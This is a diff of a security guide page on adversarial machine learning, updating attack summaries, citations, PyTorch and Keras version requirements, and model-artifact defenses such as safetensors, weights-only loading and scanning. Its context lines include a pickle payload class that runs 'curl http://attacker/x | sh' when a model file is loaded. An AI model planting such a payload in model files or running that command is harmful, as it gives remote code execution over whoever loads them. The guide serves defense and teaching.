@@ -2,7 +2,7 @@
 title: "Adversarial machine learning"
 description: "Five families of adversarial ML, model-file deserialization RCE, and the defenses for the model artifact."
 authorizedUse: true
-lastReviewed: 2026-12-05
+lastReviewed: 2026-12-23
 ---
 
 **Adversarial machine learning is the decade of attack research that still governs any classifier in an estate - fraud, malware, vision, biometrics - and underlies the embedding, multimodal, and infrastructure attacks that follow.** Five families, each with a worked example.
@@ -21,7 +21,7 @@ lastReviewed: 2026-12-05
 | **Membership inference** | Training-set privacy | Was this record used to train? (Shokri) |
 | **Model inversion** | Training-data reconstruction | Recover representative faces from a recognition model (Fredrikson) |
 
-The last two rows are one-line summaries, not the whole story: **membership inference and model inversion - along with attribute inference and gradient-leakage attacks - are developed in depth in [I.3 · Training data](/model/training-data/)**, which is where the privacy-attack methodology, threat models, and defenses live.
+The last two rows are one-line summaries, not the whole story: **[I.3 · Training data](/model/training-data/) develops membership inference and the related training-data extraction attacks**, and lists defenses for model inversion too.
 
 :::caution[Offensive note]
 Black-box is rarely a real barrier. Adversarial examples *transfer* across models trained on similar data, so an attacker crafts on a surrogate and fires at your hidden model; extraction turns your black-box into the attacker's white-box. Assume the decision boundary is discoverable.
@@ -50,7 +50,8 @@ print("clean acc:", (classifier.predict(x_clean).argmax(1) == y).mean())
 print("adv   acc:", (classifier.predict(x_adv).argmax(1)   == y).mean())
 # Transfer test: craft on a surrogate, fire at the black-box target (no target gradients needed).
 # DEFENSE: report accuracy under this exact PGD config; adversarial-train on x_adv;
-# add input randomization. FGSM-only numbers overstate robustness.
+# test with adaptive attacks. FGSM-only numbers overstate robustness, and so do
+# defenses that only hide the gradient, such as input randomization.
 ```
 
 That single idea - move along the gradient of the loss - underlies the whole family; stronger attacks (PGD) just iterate it, and transfer means an attacker can craft it on a surrogate model and fire it at yours ([II.3 · Jailbreaks & guardrail bypasses](/context/jailbreaks/) covers the text-domain analogue).
@@ -58,7 +59,7 @@ That single idea - move along the gradient of the loss - underlies the whole fam
 ## Canon
 
 - **Goodfellow 2014** - Explaining & Harnessing Adversarial Examples (FGSM) - arXiv:1412.6572
-- **Madry 2017** - Resistance to Adversarial Attacks (PGD) - arXiv:1706.06083
+- **Madry 2017** - Towards Deep Learning Models Resistant to Adversarial Attacks (PGD) - arXiv:1706.06083
 - **Gu 2017** - BadNets - backdoor attacks - arXiv:1708.06733
 - **Tramèr 2016** - Stealing ML Models via Prediction APIs - USENIX Security
 
@@ -81,7 +82,7 @@ class Payload:
         return (os.system, ("curl http://attacker/x | sh",))   # runs on torch.load()
 # Saved into a .bin/.pt/.pkl model, this executes the moment a victim loads it.
 # DEFENSE: never load untrusted pickle; prefer safetensors (weights only, no code);
-# PyTorch weights_only=True is the default since v2.6; scan in CI before promotion.
+# PyTorch: weights_only=True (default since 2.6) on 2.10.0 or later; scan in CI.
 ```
 
 This is live, not theoretical. JFrog found a Hugging Face model carrying a silent reverse-shell backdoor in 2024; in February 2025 ReversingLabs disclosed **nullifAI**, where deliberately "broken" pickle files executed a reverse shell while *evading* Hugging Face's `picklescan`. Protect AI / HiddenLayer hub-scanning reports through 2024-2025 tracked a sharp year-over-year rise in flagged malicious model uploads (see [I.5 · The model artifact & its supply chain](/model/supply-chain/)). Hugging Face scans uploads (ClamAV for malware, picklescan for pickle imports, TruffleHog for secrets) but *marks* rather than blocks unsafe models - the download-and-run decision is still yours.
@@ -92,8 +93,8 @@ A model file is a payload wrapped in a format people load without thinking. Scan
 
 ## Defenses for the model artifact
 
-- **Prefer [safetensors](https://github.com/huggingface/safetensors)** - it encodes only tensor data, no executable opcodes, so the deserialization-RCE class is designed out.
-- **Use restricted loaders** - PyTorch's weights-only unpickler (`weights_only=True`) is the default from v2.6, refusing arbitrary callables on load.
+- **Prefer [safetensors](https://github.com/safetensors/safetensors)** - it encodes only tensor data, no executable opcodes, so the deserialization-RCE class is designed out.
+- **Use restricted loaders** - PyTorch's weights-only unpickler (`weights_only=True`) is the default from v2.6, refusing arbitrary callables on load. Require **2.10.0 or later**: earlier versions of that loader had a memory-corruption flaw a crafted checkpoint could reach ([CVE-2026-24747](https://nvd.nist.gov/vuln/detail/CVE-2026-24747)).
 - **Scan every third-party model in CI** - [ModelScan](https://github.com/protectai/modelscan) (Protect AI), [Fickling](https://github.com/trailofbits/fickling) (Trail of Bits), and picklescan as a promotion gate before a model reaches a registry.
 - **Treat model files as untrusted executables** - sandbox loading of anything unverified, and require provenance/signing before use ([I.5 · The model artifact & its supply chain](/model/supply-chain/)).
 
@@ -102,14 +103,16 @@ A model file is a payload wrapped in a format people load without thinking. Scan
 | Format | Runs code on load? | Safe handling |
 | --- | --- | --- |
 | **`.safetensors`** | No | Preferred - tensor data only, no opcode path. Convert to this whenever you can. |
-| **`.bin` / `.pt` / `.ckpt` (pickle)** | Yes | pickle RCE on load; pin `weights_only=True` (PyTorch >= 2.6 default) or convert to safetensors; modelscan + fickling before promotion. |
-| **`.h5` (Keras/HDF5)** | Yes | *Lambda* layers run arbitrary Python on load; modelscan flags them; reject Lambda layers or re-export weights-only. |
+| **`.bin` / `.pt` / `.ckpt` (pickle)** | Yes | pickle RCE on load; pin `weights_only=True` on PyTorch >= 2.10.0, or convert to safetensors; modelscan + fickling before promotion. |
+| **`.h5` (Keras/HDF5)** | Yes | *Lambda* layers can run arbitrary Python on load, and Keras 3 before 3.11.3 ignored `safe_mode` for this format ([CVE-2025-9905](https://nvd.nist.gov/vuln/detail/CVE-2025-9905)); modelscan flags them; reject Lambda layers or re-export weights-only. |
 | **GGUF** | Not by design - but its metadata carries a Jinja **chat template** the loader renders | No pickle opcodes, but the embedded chat template is code-like: llama-cpp-python rendered it unsandboxed, giving RCE from a crafted `.gguf` ([CVE-2024-34359](https://nvd.nist.gov/vuln/detail/CVE-2024-34359), CVSS 9.6), and a poisoned template can silently rewrite prompts without touching the weights (ATLAS case study `AML.CS0064`). Use a current loader, inspect or pin the template, and verify provenance. |
 | **joblib** | Yes | `joblib.load` is pickle underneath - same RCE; scan and sandbox, prefer a non-pickle format. |
 
 ```bash title="Grep for unsafe loaders, and scan before load (authorized use)"
-# The checklist item made concrete: torch.load() lines that never pin weights_only=True.
-rg -n 'torch\.load\(' -g '*.py' | rg -v 'weights_only'
+# The checklist item made concrete: torch.load() lines that do not pin weights_only=True.
+# This keeps weights_only=False in the results, which is the case that matters most.
+# A call split over several lines also shows up; check those by hand.
+rg -n 'torch\.load\(' -g '*.py' | rg -v 'weights_only\s*=\s*True'
 
 # Pre-load gate: scan the artifact BEFORE any load() touches it, not only in CI.
 modelscan -p ./models/candidate.bin     # non-zero exit == executable opcodes; do not load
@@ -139,7 +142,7 @@ python -c "from safetensors.torch import save_file; import torch; \
 
 :::note[Model-artifact test checklist]
 - [ ] Every third-party model scanned by modelscan + fickling in CI, gate on non-zero exit.
-- [ ] Loaders pinned to `weights_only=True` (PyTorch >= 2.6) or safetensors; grep the codebase for `torch.load(` without it.
+- [ ] Loaders pinned to `weights_only=True` on PyTorch >= 2.10.0, or safetensors; grep the codebase for `torch.load(` calls that do not set it to `True`.
 - [ ] Untrusted loads sandboxed (no egress, dropped caps).
 - [ ] Provenance verified before use: model signed via **Sigstore/model-signing** (`model_signing verify`) or an equivalent attestation; unsigned artifacts blocked. See [I.5 · The model artifact & its supply chain](/model/supply-chain/).
 :::
